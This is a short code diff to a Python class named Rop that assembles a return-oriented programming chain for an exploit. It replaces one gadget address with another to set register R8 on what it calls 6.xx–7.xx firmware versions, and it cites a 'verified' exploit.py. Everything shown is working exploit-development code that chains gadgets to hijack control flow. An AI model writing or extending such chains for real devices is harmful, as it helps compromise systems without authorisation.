@@ -229,7 +229,10 @@ class Rop:
             self.qw(self._lc(LC_POP_RDI))        # r14 = trash eater
             self.qw(self.LK_base + LK['mov_r8_rbx_call_r14'])
         elif LC_MOV_R8_RBX_CALL_RAX is not None:
-            self.qw(self.LK_base + LK_POP_RBX_R14)
+            # Use the LC pop rbx/r14 gadget, matching exploit.py's verified
+            # 6.xx-7.xx R8=0 sequence (the LK pop_rbx_r14 gadget is not used
+            # on these firmware versions).
+            self.qw(self._lc(LC_POP_RBX_R14))
             self.qw(value)
             self.qw(0)                            # r14 = don't care
             self.pop_rax(self._lc(LC_POP_RDI))   # rax = trash eater
